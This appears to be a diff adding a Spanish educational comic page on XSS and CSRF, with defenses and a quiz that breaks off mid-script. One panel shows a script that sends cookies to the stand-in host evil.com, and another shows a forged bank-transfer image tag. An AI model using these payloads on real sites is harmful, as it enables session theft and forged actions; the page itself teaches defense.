@@ -1,0 +1,900 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>XSS & CSRF - El Cómic de Seguridad 🍎</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Bangers&family=Comic+Neue:wght@400;700&family=Fredoka+One&display=swap');
+
+  :root {
+    --ink: #1a1a2e;
+    --panel-bg: #fffdf0;
+    --red: #e63946;
+    --blue: #457b9d;
+    --green: #2d6a4f;
+    --yellow: #f4d35e;
+    --orange: #f77f00;
+    --purple: #7b2d8b;
+    --light-red: #fff0f0;
+    --light-blue: #f0f4ff;
+    --border: 3px solid #1a1a2e;
+    --shadow: 5px 5px 0px #1a1a2e;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: 'Comic Neue', cursive;
+    background: #f0e6d2;
+    background-image:
+      repeating-linear-gradient(0deg, transparent, transparent 39px, rgba(0,0,0,0.07) 39px, rgba(0,0,0,0.07) 40px),
+      repeating-linear-gradient(90deg, transparent, transparent 39px, rgba(0,0,0,0.04) 39px, rgba(0,0,0,0.04) 40px);
+    min-height: 100vh;
+    padding: 20px;
+    color: var(--ink);
+  }
+
+  .cover {
+    max-width: 860px;
+    margin: 0 auto 30px;
+    background: var(--ink);
+    border: 5px solid var(--ink);
+    border-radius: 12px;
+    padding: 30px;
+    text-align: center;
+    box-shadow: 8px 8px 0 #a0836a;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .cover::before {
+    content: '';
+    position: absolute;
+    top: -30px; right: -30px;
+    width: 200px; height: 200px;
+    background: var(--yellow);
+    border-radius: 50%;
+    opacity: 0.15;
+  }
+
+  .cover h1 {
+    font-family: 'Bangers', cursive;
+    font-size: clamp(2.2rem, 6vw, 4rem);
+    color: var(--yellow);
+    letter-spacing: 3px;
+    text-shadow: 4px 4px 0 var(--orange);
+    line-height: 1.1;
+  }
+
+  .cover .subtitle {
+    font-family: 'Fredoka One', cursive;
+    color: #ccc;
+    font-size: 1.1rem;
+    margin-top: 8px;
+  }
+
+  .tabs {
+    max-width: 860px;
+    margin: 0 auto 10px;
+    display: flex;
+    gap: 8px;
+  }
+
+  .tab-btn {
+    font-family: 'Bangers', cursive;
+    font-size: 1.3rem;
+    letter-spacing: 1px;
+    padding: 10px 24px;
+    border: var(--border);
+    border-radius: 8px 8px 0 0;
+    cursor: pointer;
+    transition: all 0.15s;
+    box-shadow: 4px 4px 0 var(--ink);
+  }
+
+  .tab-btn.xss { background: var(--red); color: white; }
+  .tab-btn.csrf { background: var(--blue); color: white; }
+  .tab-btn.quiz { background: var(--purple); color: white; }
+
+  .tab-btn.active, .tab-btn:hover {
+    transform: translateY(-3px);
+    box-shadow: 4px 7px 0 var(--ink);
+  }
+
+  .tab-content { display: none; }
+  .tab-content.active { display: block; }
+
+  /* COMIC PANELS */
+  .comic-container {
+    max-width: 860px;
+    margin: 0 auto;
+    background: white;
+    border: 5px solid var(--ink);
+    border-radius: 0 12px 12px 12px;
+    padding: 20px;
+    box-shadow: 8px 8px 0 #a0836a;
+  }
+
+  .chapter-title {
+    font-family: 'Bangers', cursive;
+    font-size: 2rem;
+    letter-spacing: 2px;
+    padding: 12px 20px;
+    border: var(--border);
+    border-radius: 8px;
+    margin-bottom: 20px;
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+
+  .chapter-title.red { background: var(--red); color: white; box-shadow: var(--shadow); }
+  .chapter-title.blue { background: var(--blue); color: white; box-shadow: var(--shadow); }
+
+  .panels-grid {
+    display: grid;
+    gap: 12px;
+  }
+
+  .row-2 { grid-template-columns: 1fr 1fr; }
+  .row-3 { grid-template-columns: 1fr 1fr 1fr; }
+  .row-1 { grid-template-columns: 1fr; }
+  .row-wide-narrow { grid-template-columns: 2fr 1fr; }
+  .row-narrow-wide { grid-template-columns: 1fr 2fr; }
+
+  .panel {
+    border: var(--border);
+    border-radius: 8px;
+    padding: 16px;
+    position: relative;
+    min-height: 160px;
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+    overflow: hidden;
+  }
+
+  .panel.yellow-bg { background: #fffbe6; }
+  .panel.red-bg { background: #fff0f0; }
+  .panel.blue-bg { background: #f0f4ff; }
+  .panel.green-bg { background: #f0fff4; }
+  .panel.dark-bg { background: var(--ink); color: white; }
+  .panel.orange-bg { background: #fff5e6; }
+
+  .panel-num {
+    position: absolute;
+    top: 8px; left: 8px;
+    font-family: 'Bangers', cursive;
+    font-size: 1.1rem;
+    background: var(--ink);
+    color: white;
+    width: 24px; height: 24px;
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+  }
+
+  .scene {
+    font-size: clamp(2.5rem, 5vw, 4rem);
+    text-align: center;
+    line-height: 1.2;
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-wrap: wrap;
+    gap: 4px;
+  }
+
+  .bubble {
+    border: 2.5px solid var(--ink);
+    border-radius: 16px;
+    padding: 8px 12px;
+    font-size: 0.85rem;
+    font-weight: 700;
+    position: relative;
+    max-width: 100%;
+  }
+
+  .bubble.speech { background: white; border-radius: 16px 16px 4px 16px; }
+  .bubble.thought { background: #f0f0ff; border-style: dashed; }
+  .bubble.evil { background: #1a1a2e; color: var(--yellow); border-color: var(--red); }
+  .bubble.warning { background: var(--yellow); border-color: var(--orange); }
+  .bubble.success { background: #d4edda; border-color: var(--green); color: var(--green); }
+  .bubble.danger { background: var(--red); color: white; border-color: #a00; }
+
+  .caption {
+    font-size: 0.8rem;
+    font-weight: 700;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+    border: 2px solid var(--ink);
+    padding: 4px 8px;
+    border-radius: 4px;
+    background: var(--yellow);
+    display: inline-block;
+    align-self: flex-start;
+  }
+
+  .caption.red { background: var(--red); color: white; }
+  .caption.blue { background: var(--blue); color: white; }
+  .caption.dark { background: var(--ink); color: var(--yellow); }
+
+  .panel-text {
+    font-size: 0.88rem;
+    line-height: 1.5;
+    font-weight: 700;
+  }
+
+  /* CODE SNIPPET */
+  .code-box {
+    background: #1a1a2e;
+    color: #a8ff78;
+    font-family: 'Courier New', monospace;
+    font-size: 0.75rem;
+    padding: 10px;
+    border-radius: 6px;
+    border: 2px solid var(--red);
+    overflow-x: auto;
+    white-space: pre;
+    line-height: 1.6;
+  }
+
+  .code-box .evil { color: #ff6b6b; font-weight: bold; }
+  .code-box .normal { color: #a8ff78; }
+
+  /* CHARACTERS */
+  .char { font-size: 1.8rem; }
+  .big-char { font-size: 3rem; }
+
+  /* ARROW */
+  .arrow {
+    font-size: 1.5rem;
+    text-align: center;
+    color: var(--red);
+    font-weight: 900;
+  }
+
+  /* DIVIDER */
+  .section-divider {
+    margin: 20px 0;
+    border: none;
+    border-top: 3px dashed var(--ink);
+    opacity: 0.3;
+  }
+
+  /* SUMMARY BOX */
+  .summary-box {
+    border: 4px solid var(--ink);
+    border-radius: 12px;
+    padding: 20px;
+    margin-top: 20px;
+    box-shadow: var(--shadow);
+  }
+
+  .summary-box h3 {
+    font-family: 'Bangers', cursive;
+    font-size: 1.6rem;
+    letter-spacing: 1px;
+    margin-bottom: 12px;
+  }
+
+  .summary-box.red { background: #fff0f0; border-color: var(--red); }
+  .summary-box.blue { background: #f0f4ff; border-color: var(--blue); }
+
+  .steps {
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+    list-style: none;
+  }
+
+  .step {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    padding: 8px 12px;
+    border: 2px solid var(--ink);
+    border-radius: 8px;
+    background: white;
+    font-weight: 700;
+    font-size: 0.9rem;
+  }
+
+  .step-num {
+    font-family: 'Bangers', cursive;
+    font-size: 1.3rem;
+    min-width: 28px;
+    color: var(--red);
+  }
+
+  .step-num.blue { color: var(--blue); }
+
+  /* QUIZ */
+  .quiz-container {
+    max-width: 860px;
+    margin: 0 auto;
+    background: white;
+    border: 5px solid var(--ink);
+    border-radius: 0 12px 12px 12px;
+    padding: 20px;
+    box-shadow: 8px 8px 0 #a0836a;
+  }
+
+  .quiz-header {
+    font-family: 'Bangers', cursive;
+    font-size: 2rem;
+    color: var(--purple);
+    text-align: center;
+    text-shadow: 3px 3px 0 var(--ink);
+    margin-bottom: 20px;
+  }
+
+  .question-card {
+    border: var(--border);
+    border-radius: 10px;
+    padding: 16px;
+    margin-bottom: 16px;
+    background: var(--panel-bg);
+    box-shadow: 4px 4px 0 var(--ink);
+    transition: all 0.2s;
+  }
+
+  .question-text {
+    font-weight: 700;
+    font-size: 1rem;
+    margin-bottom: 12px;
+    display: flex;
+    gap: 10px;
+    align-items: flex-start;
+  }
+
+  .q-num {
+    font-family: 'Bangers', cursive;
+    font-size: 1.3rem;
+    color: var(--purple);
+    min-width: 28px;
+  }
+
+  .options {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 8px;
+  }
+
+  .option-btn {
+    font-family: 'Comic Neue', cursive;
+    font-weight: 700;
+    font-size: 0.88rem;
+    padding: 10px 14px;
+    border: 2.5px solid var(--ink);
+    border-radius: 8px;
+    background: white;
+    cursor: pointer;
+    transition: all 0.15s;
+    text-align: left;
+    box-shadow: 3px 3px 0 var(--ink);
+  }
+
+  .option-btn:hover:not(:disabled) {
+    transform: translateY(-2px);
+    box-shadow: 3px 5px 0 var(--ink);
+    background: var(--yellow);
+  }
+
+  .option-btn.correct { background: #d4edda; border-color: var(--green); box-shadow: 3px 3px 0 var(--green); }
+  .option-btn.wrong { background: #f8d7da; border-color: var(--red); box-shadow: 3px 3px 0 var(--red); }
+  .option-btn:disabled { cursor: default; }
+
+  .feedback {
+    margin-top: 10px;
+    padding: 8px 12px;
+    border-radius: 6px;
+    font-weight: 700;
+    font-size: 0.88rem;
+    display: none;
+    border: 2px solid;
+  }
+
+  .feedback.show { display: block; }
+  .feedback.correct { background: #d4edda; border-color: var(--green); color: var(--green); }
+  .feedback.wrong { background: #f8d7da; border-color: var(--red); color: var(--red); }
+
+  .score-board {
+    font-family: 'Bangers', cursive;
+    font-size: 1.8rem;
+    text-align: center;
+    padding: 16px;
+    border: 4px solid var(--purple);
+    border-radius: 12px;
+    background: #f9f0ff;
+    box-shadow: var(--shadow);
+    color: var(--purple);
+    letter-spacing: 2px;
+    margin-top: 20px;
+  }
+
+  .reset-btn {
+    font-family: 'Bangers', cursive;
+    font-size: 1.3rem;
+    letter-spacing: 1px;
+    padding: 12px 28px;
+    border: var(--border);
+    border-radius: 8px;
+    background: var(--purple);
+    color: white;
+    cursor: pointer;
+    display: block;
+    margin: 16px auto 0;
+    box-shadow: var(--shadow);
+    transition: all 0.15s;
+  }
+
+  .reset-btn:hover {
+    transform: translateY(-2px);
+    box-shadow: 5px 7px 0 var(--ink);
+  }
+
+  /* RESPONSIVE */
+  @media (max-width: 600px) {
+    .row-2, .row-3, .row-wide-narrow, .row-narrow-wide {
+      grid-template-columns: 1fr;
+    }
+    .options { grid-template-columns: 1fr; }
+    .tabs { flex-wrap: wrap; }
+  }
+
+  /* INTRO BANNER */
+  .intro-banner {
+    background: var(--yellow);
+    border: var(--border);
+    border-radius: 8px;
+    padding: 12px 16px;
+    font-weight: 700;
+    font-size: 0.92rem;
+    margin-bottom: 20px;
+    box-shadow: var(--shadow);
+    display: flex;
+    gap: 10px;
+    align-items: center;
+  }
+
+  /* ZAP effect */
+  @keyframes zap {
+    0%, 100% { transform: scale(1); }
+    50% { transform: scale(1.08) rotate(-2deg); }
+  }
+  .zap { animation: zap 0.5s ease; }
+
+  .sfx {
+    font-family: 'Bangers', cursive;
+    font-size: 1.4rem;
+    color: var(--red);
+    text-shadow: 2px 2px 0 var(--orange);
+    letter-spacing: 2px;
+    align-self: center;
+    text-align: center;
+  }
+
+  .compare-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 16px;
+    margin-top: 20px;
+  }
+
+  .compare-card {
+    border: 4px solid var(--ink);
+    border-radius: 12px;
+    padding: 16px;
+    box-shadow: var(--shadow);
+  }
+
+  .compare-card h4 {
+    font-family: 'Bangers', cursive;
+    font-size: 1.5rem;
+    letter-spacing: 1px;
+    margin-bottom: 10px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .compare-card.red { background: #fff0f0; }
+  .compare-card.blue { background: #f0f4ff; }
+
+  @media (max-width: 600px) {
+    .compare-grid { grid-template-columns: 1fr; }
+  }
+</style>
+</head>
+<body>
+
+<div class="cover">
+  <div style="font-size:3.5rem;margin-bottom:8px;">🍎🔐🍎</div>
+  <h1>¡HACKEA-DOS!<br>EL CÓMIC</h1>
+  <div class="subtitle">XSS & CSRF explicados con manzanitas 🍎</div>
+</div>
+
+<div class="tabs">
+  <button class="tab-btn xss active" onclick="showTab('xss')">🔴 XSS</button>
+  <button class="tab-btn csrf" onclick="showTab('csrf')">🔵 CSRF</button>
+  <button class="tab-btn quiz" onclick="showTab('quiz')">🟣 ¡QUIZ!</button>
+</div>
+
+<!-- ===== XSS TAB ===== -->
+<div id="tab-xss" class="tab-content active">
+<div class="comic-container">
+  <div class="chapter-title red">⚡ Capítulo 1: El Ataque XSS — El Ladrón de Secretos</div>
+
+  <div class="intro-banner">
+    🍎 <span><b>XSS (Cross-Site Scripting)</b>: El atacante logra <u>inyectar código malicioso</u> en una página web para que se ejecute en el navegador de otras personas y así robar su información.</span>
+  </div>
+
+  <!-- PANELS ROW 1 -->
+  <div class="panels-grid row-2">
+    <div class="panel yellow-bg">
+      <span class="panel-num">1</span>
+      <span class="caption">El Mundo Normal</span>
+      <div class="scene">🌐🏪🍎</div>
+      <div class="bubble speech">¡Bienvenido a ManzanaShop! Puedes escribir reseñas de productos 📝</div>
+    </div>
+    <div class="panel red-bg">
+      <span class="panel-num">2</span>
+      <span class="caption red">Llega el Villano</span>
+      <div class="scene">😈💻</div>
+      <div class="bubble evil">Jajaja... voy a escribir algo <i>especial</i> en la reseña...</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 2 -->
+  <div class="panels-grid row-1" style="margin-top:12px;">
+    <div class="panel dark-bg">
+      <span class="panel-num">3</span>
+      <span class="caption dark">El Código Maldito</span>
+      <div class="panel-text" style="color:#ccc;margin:6px 0;">"Reseña del producto:" <span style="color:var(--yellow)">(lo que escribe el villano)</span></div>
+      <div class="code-box">¡Qué buenas manzanas! 🍎
+<span class="evil">&lt;script&gt;
+  fetch('https://evil.com/robar?cookie=' + document.cookie)
+&lt;/script&gt;</span></div>
+      <div class="bubble warning" style="margin-top:8px;">⚠️ En lugar de texto normal, el villano inyecta código JavaScript</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 3 -->
+  <div class="panels-grid row-3" style="margin-top:12px;">
+    <div class="panel orange-bg">
+      <span class="panel-num">4</span>
+      <span class="caption">La Tienda lo Guarda</span>
+      <div class="scene">💾🏪</div>
+      <div class="panel-text">La tienda guarda la "reseña" sin verificar que contiene código 😬</div>
+    </div>
+    <div class="panel red-bg" style="align-items:center;justify-content:center;">
+      <div class="sfx">¡ZAP!</div>
+      <div class="scene" style="font-size:2.5rem;">🍎👤➡️💀</div>
+    </div>
+    <div class="panel red-bg">
+      <span class="panel-num">5</span>
+      <span class="caption red">Víctima inocente</span>
+      <div class="scene">😊💻🍎</div>
+      <div class="bubble speech">Voy a ver las reseñas de este producto...</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 4 -->
+  <div class="panels-grid row-wide-narrow" style="margin-top:12px;">
+    <div class="panel red-bg">
+      <span class="panel-num">6</span>
+      <span class="caption red">¡El Código se Ejecuta!</span>
+      <div class="panel-text">El navegador de la víctima carga la página, ve el script y LO EJECUTA sin saber que es malicioso 😱</div>
+      <div class="scene" style="font-size:2rem;">🖥️ → 🍪💨 → 😈</div>
+      <div class="bubble danger">El script roba las cookies de sesión y las manda al servidor del villano</div>
+    </div>
+    <div class="panel dark-bg" style="justify-content:center;align-items:center;gap:12px;">
+      <div style="font-size:2.5rem;text-align:center;">😈<br>📬</div>
+      <div class="bubble evil" style="font-size:0.8rem;">¡Recibí las cookies! Ahora puedo acceder a su cuenta como si fuera él 🍪</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 5 -->
+  <div class="panels-grid row-2" style="margin-top:12px;">
+    <div class="panel green-bg">
+      <span class="panel-num">7</span>
+      <span class="caption" style="background:var(--green);color:white;">🛡️ Cómo Prevenirlo</span>
+      <ul class="steps" style="margin-top:4px;">
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Escapar/sanitizar todo el HTML que venga del usuario</span></li>
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Usar Content Security Policy (CSP)</span></li>
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Flags HttpOnly en las cookies</span></li>
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Validar inputs en servidor y cliente</span></li>
+      </ul>
+    </div>
+    <div class="panel yellow-bg" style="align-items:center;justify-content:center;text-align:center;">
+      <div style="font-size:2.5rem;">🍎🔒✅</div>
+      <div class="bubble success">¡Con sanitización, el código se muestra como texto inofensivo, no se ejecuta!</div>
+      <div class="code-box" style="font-size:0.7rem;margin-top:8px;">&amp;lt;script&amp;gt; ← texto, no código 😮‍💨</div>
+    </div>
+  </div>
+
+  <div class="summary-box red">
+    <h3>🔴 Resumen XSS</h3>
+    <ul class="steps">
+      <li class="step"><span class="step-num">1</span><span>Atacante encuentra campo donde el sitio muestra lo que el usuario escribe</span></li>
+      <li class="step"><span class="step-num">2</span><span>Inyecta código JavaScript malicioso en lugar de texto normal</span></li>
+      <li class="step"><span class="step-num">3</span><span>Otros usuarios visitan la página y su navegador ejecuta el código</span></li>
+      <li class="step"><span class="step-num">4</span><span>El código roba cookies, tokens, datos sensibles o redirige al usuario</span></li>
+    </ul>
+    <div class="bubble danger" style="margin-top:12px;font-size:0.9rem;">💡 Clave: el ataque VIVE en la página web y se ejecuta en el navegador de la víctima</div>
+  </div>
+</div>
+</div>
+
+<!-- ===== CSRF TAB ===== -->
+<div id="tab-csrf" class="tab-content">
+<div class="comic-container">
+  <div class="chapter-title blue">🌀 Capítulo 2: El Ataque CSRF — El Títere Sin Hilos</div>
+
+  <div class="intro-banner">
+    🍎 <span><b>CSRF (Cross-Site Request Forgery)</b>: El atacante <u>engaña al navegador</u> para que envíe solicitudes no deseadas a un sitio usando la sesión activa del usuario, sin necesidad de robar nada.</span>
+  </div>
+
+  <!-- PANELS ROW 1 -->
+  <div class="panels-grid row-2">
+    <div class="panel yellow-bg">
+      <span class="panel-num">1</span>
+      <span class="caption">Situación Inicial</span>
+      <div class="scene">🍎🏦💻</div>
+      <div class="bubble speech">Acabo de entrar a ManzanaBank. Tengo sesión activa 🔓</div>
+    </div>
+    <div class="panel red-bg">
+      <span class="panel-num">2</span>
+      <span class="caption red">La Trampa</span>
+      <div class="scene">😈✉️</div>
+      <div class="bubble evil">Le envío un correo tentador... 😏</div>
+      <div class="bubble speech" style="margin-top:4px;font-size:0.8rem;">📧 "¡GANASTE una manzana gratis! Haz clic aquí 🍎🎁"</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 2 -->
+  <div class="panels-grid row-3" style="margin-top:12px;">
+    <div class="panel orange-bg">
+      <span class="panel-num">3</span>
+      <span class="caption">La Víctima Cae</span>
+      <div class="scene">😊👆🔗</div>
+      <div class="bubble speech">¡Ooh! Una manzana gratis, voy a verlo...</div>
+    </div>
+    <div class="panel red-bg" style="align-items:center;justify-content:center;">
+      <div class="sfx">¡BOOM!</div>
+      <div class="scene">🌐💣</div>
+      <div class="panel-text" style="text-align:center;font-size:0.8rem;">La página maliciosa se carga...</div>
+    </div>
+    <div class="panel dark-bg">
+      <span class="panel-num">4</span>
+      <span class="caption dark">La Página Trampa</span>
+      <div class="code-box" style="font-size:0.7rem;margin-top:6px;"><span class="evil">&lt;img src="https://manzanabank.com
+  /transferir?monto=5000
+  &amp;para=Villano"&gt;</span></div>
+      <div style="color:#ccc;font-size:0.78rem;margin-top:6px;">Una imagen invisible que hace una solicitud al banco 😱</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 3 -->
+  <div class="panels-grid row-1" style="margin-top:12px;">
+    <div class="panel blue-bg">
+      <span class="panel-num">5</span>
+      <span class="caption blue">El Momento Crítico</span>
+      <div style="display:flex;align-items:center;gap:12px;flex-wrap:wrap;justify-content:center;margin:10px 0;">
+        <div style="text-align:center;">
+          <div style="font-size:2.5rem;">🖥️</div>
+          <div style="font-size:0.75rem;font-weight:700;">Navegador<br>de la víctima</div>
+        </div>
+        <div class="arrow">➡️</div>
+        <div style="border:3px solid var(--blue);border-radius:8px;padding:8px;background:white;font-size:0.75rem;font-weight:700;text-align:center;max-width:200px;">
+          🍪 "Hola banco, soy yo (con mis cookies)<br>¡Transfiere $5000 al Villano por favor!"
+        </div>
+        <div class="arrow">➡️</div>
+        <div style="text-align:center;">
+          <div style="font-size:2.5rem;">🏦</div>
+          <div style="font-size:0.75rem;font-weight:700;">ManzanaBank</div>
+        </div>
+      </div>
+      <div class="bubble warning">⚠️ El banco ve cookies válidas y cree que la solicitud es legítima. ¡La víctima nunca apretó "Transferir"!</div>
+    </div>
+  </div>
+
+  <!-- PANELS ROW 4 -->
+  <div class="panels-grid row-2" style="margin-top:12px;">
+    <div class="panel red-bg">
+      <span class="panel-num">6</span>
+      <span class="caption red">El Resultado</span>
+      <div class="scene">😱💸😈</div>
+      <div class="bubble danger">¡Transferencia realizada! El banco ejecutó la orden sin que la víctima lo supiera 🤯</div>
+      <div class="panel-text" style="margin-top:6px;">La víctima ni siquiera sabe qué pasó. Solo ve una "imagen rota"...</div>
+    </div>
+    <div class="panel green-bg">
+      <span class="panel-num">7</span>
+      <span class="caption" style="background:var(--green);color:white;">🛡️ Cómo Prevenirlo</span>
+      <ul class="steps" style="margin-top:4px;">
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Tokens CSRF únicos por formulario/sesión</span></li>
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Atributo SameSite en las cookies</span></li>
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Verificar cabecera Origin/Referer</span></li>
+        <li class="step"><span class="step-num" style="color:var(--green);">✓</span><span>Confirmación extra para acciones sensibles</span></li>
+      </ul>
+    </div>
+  </div>
+
+  <!-- KEY DIFFERENCE -->
+  <div class="compare-grid">
+    <div class="compare-card red">
+      <h4>⚡ XSS</h4>
+      <div class="panel-text">
+        🍎 "Inyecto código en TU sitio para que corra en el navegador de otros"<br><br>
+        🎯 Objetivo: <b>Robar datos</b> (cookies, tokens, info)<br><br>
+        🦠 El código malicioso <b>vive en el sitio víctima</b>
+      </div>
+    </div>
+    <div class="compare-card blue">
+      <h4>🌀 CSRF</h4>
+      <div class="panel-text">
+        🍎 "Engaño a TU navegador para que haga cosas sin que lo sepas"<br><br>
+        🎯 Objetivo: <b>Ejecutar acciones</b> (transferir, cambiar datos)<br><br>
+        🎭 El código malicioso <b>vive en un sitio externo</b>
+      </div>
+    </div>
+  </div>
+
+  <div class="summary-box blue" style="margin-top:16px;">
+    <h3>🔵 Resumen CSRF</h3>
+    <ul class="steps">
+      <li class="step"><span class="step-num blue">1</span><span>Víctima tiene sesión activa en un sitio legítimo (banco, redes, etc.)</span></li>
+      <li class="step"><span class="step-num blue">2</span><span>Atacante le envía un link o página con solicitudes ocultas al sitio legítimo</span></li>
+      <li class="step"><span class="step-num blue">3</span><span>Víctima visita esa página (sin saber la trampa)</span></li>
+      <li class="step"><span class="step-num blue">4</span><span>El navegador envía las solicitudes automáticamente con las cookies de sesión</span></li>
+      <li class="step"><span class="step-num blue">5</span><span>El sitio legítimo ejecuta la acción creyendo que es la víctima quien la pidió</span></li>
+    </ul>
+    <div class="bubble" style="margin-top:12px;font-size:0.9rem;background:#e0f0ff;border-color:var(--blue);">💡 Clave: no necesita robar nada, solo ENGAÑAR al navegador para que use la sesión existente</div>
+  </div>
+</div>
+</div>
+
+<!-- ===== QUIZ TAB ===== -->
+<div id="tab-quiz" class="tab-content">
+<div class="quiz-container">
+  <div class="quiz-header">🧠 ¡DEMUESTRA LO QUE APRENDISTE! 🍎</div>
+
+  <div class="score-board" id="scoreBoard">⭐ Puntuación: <span id="score">0</span> / <span id="total">6</span></div>
+
+  <div id="quiz-questions">
+
+    <div class="question-card" id="q1">
+      <div class="question-text"><span class="q-num">1.</span><span>¿Cuál es el objetivo principal de un ataque XSS?</span></div>
+      <div class="options">
+        <button class="option-btn" onclick="answer(this,'q1','wrong')">🌀 Ejecutar acciones en nombre del usuario</button>
+        <button class="option-btn" onclick="answer(this,'q1','correct')">💉 Inyectar código para robar información</button>
+        <button class="option-btn" onclick="answer(this,'q1','wrong')">🔒 Bloquear el servidor web</button>
+        <button class="option-btn" onclick="answer(this,'q1','wrong')">📧 Enviar spam al usuario</button>
+      </div>
+      <div class="feedback" id="fb-q1"></div>
+    </div>
+
+    <div class="question-card" id="q2">
+      <div class="question-text"><span class="q-num">2.</span><span>En CSRF, ¿el atacante necesita robar las cookies del usuario?</span></div>
+      <div class="options">
+        <button class="option-btn" onclick="answer(this,'q2','wrong')">✅ Sí, siempre necesita robarlas</button>
+        <button class="option-btn" onclick="answer(this,'q2','correct')">❌ No, engaña al navegador para usarlas sin robarlas</button>
+        <button class="option-btn" onclick="answer(this,'q2','wrong')">🤔 Solo si la sesión es corta</button>
+        <button class="option-btn" onclick="answer(this,'q2','wrong')">💾 Depende del navegador</button>
+      </div>
+      <div class="feedback" id="fb-q2"></div>
+    </div>
+
+    <div class="question-card" id="q3">
+      <div class="question-text"><span class="q-num">3.</span><span>¿Dónde "vive" el código malicioso en un ataque XSS almacenado?</span></div>
+      <div class="options">
+        <button class="option-btn" onclick="answer(this,'q3','wrong')">😈 En el servidor del atacante</button>
+        <button class="option-btn" onclick="answer(this,'q3','wrong')">💻 En el navegador de la víctima</button>
+        <button class="option-btn" onclick="answer(this,'q3','correct')">🌐 En la base de datos del sitio víctima</button>
+        <button class="option-btn" onclick="answer(this,'q3','wrong')">📱 En el dispositivo del atacante</button>
+      </div>
+      <div class="feedback" id="fb-q3"></div>
+    </div>
+
+    <div class="question-card" id="q4">
+      <div class="question-text"><span class="q-num">4.</span><span>¿Cuál defensa protege ESPECÍFICAMENTE contra CSRF?</span></div>
+      <div class="options">
+        <button class="option-btn" onclick="answer(this,'q4','wrong')">🔤 Escapar HTML del usuario</button>
+        <button class="option-btn" onclick="answer(this,'q4','correct')">🎫 Tokens CSRF únicos por solicitud</button>
+        <button class="option-btn" onclick="answer(this,'q4','wrong')">📝 Validar formato de emails</button>
+        <button class="option-btn" onclick="answer(this,'q4','wrong')">🖼️ Comprimir imágenes</button>
+      </div>
+      <div class="feedback" id="fb-q4"></div>
+    </div>
+
+    <div class="question-card" id="q5">
+      <div class="question-text"><span class="q-num">5.</span><span>Un usuario tiene sesión activa en su banco. Un atacante le manda un link que al abrirse hace una transferencia automática. ¿Qué tipo de ataque es?</span></div>
+      <div class="options">
+        <button class="option-btn" onclick="answer(this,'q5','wrong')">⚡ XSS</button>
+        <button class="option-btn" onclick="answer(this,'q5','correct')">🌀 CSRF</button>
+        <button class="option-btn" onclick="answer(this,'q5','wrong')">🔐 Brute Force</button>
+        <button class="option-btn" onclick="answer(this,'q5','wrong')">💉 SQL Injection</button>
+      </div>
+      <div class="feedback" id="fb-q5"></div>
+    </div>
+
+    <div class="question-card" id="q6">
+      <div class="question-text"><span class="q-num">6.</span><span>¿Cuál de estas prácticas ayuda a prevenir AMBOS ataques, XSS y CSRF?</span></div>
+      <div class="options">
+        <button class="option-btn" onclick="answer(this,'q6','wrong')">🎫 Solo tokens CSRF</button>
+        <button class="option-btn" onclick="answer(this,'q6','wrong')">🔤 Solo escapar HTML</button>
+        <button class="option-btn" onclick="answer(this,'q6','correct')">🍪 Cookies con flags HttpOnly + SameSite</button>
+        <button class="option-btn" onclick="answer(this,'q6','wrong')">📦 Usar solo GET, nunca POST</button>
+      </div>
+      <div class="feedback" id="fb-q6"></div>
+    </div>
+
+  </div>
+
+  <button class="reset-btn" onclick="resetQuiz()">🔄 Reintentar Quiz</button>
+</div>
+</div>
+
+<script>
+  // TABS
+  function showTab(tab) {
+    document.querySelectorAll('.tab-content').forEach(el => el.classList.remove('active'));
+    document.querySelectorAll('.tab-btn').forEach(el => el.classList.remove('active'));
+    document.getElementById('tab-' + tab).classList.add('active');
+    document.querySelector('.tab-btn.' + tab)?.classList.add('active') ||
+      document.querySelectorAll('.tab-btn')[2].classList.add('active');
+  }
+
+  document.querySelectorAll('.tab-btn').forEach((btn, i) => {
+    const tabs = ['xss','csrf','quiz'];
+    btn.onclick = () => showTab(tabs[i]);
+  });
+
+  // QUIZ
+  const answers = { q1:0, q2:0, q3:0, q4:0, q5:0, q6:0 };
+  const explanations = {
+    q1: { correct: '✅ ¡Correcto! XSS inyecta código para ejecutarse en el navegador de la víctima y robar info.', wrong: '❌ Eso es CSRF. XSS se trata de inyectar código para robar información.' },
+    q2: { correct: '✅ ¡Exacto! CSRF aprovecha la sesión existente sin necesidad de robar nada.', wrong: '❌ CSRF es más "inteligente": no necesita robar las cookies, solo engaña al navegador para usarlas.' },
+    q3: { correct: '✅ ¡Sí! En XSS almacenado, el código se guarda en la BD y afecta a todos los que visitan la página.', wrong: '❌ En XSS almacenado, el código se guarda en la base de datos del sitio atacado.' },
+    q4: { correct: '✅ ¡Correcto! Los tokens CSRF únicos aseguran que la solicitud viene del formulario legítimo.', wrong: '❌ Eso no es específico para CSRF. Los tokens CSRF son la defensa principal.' },
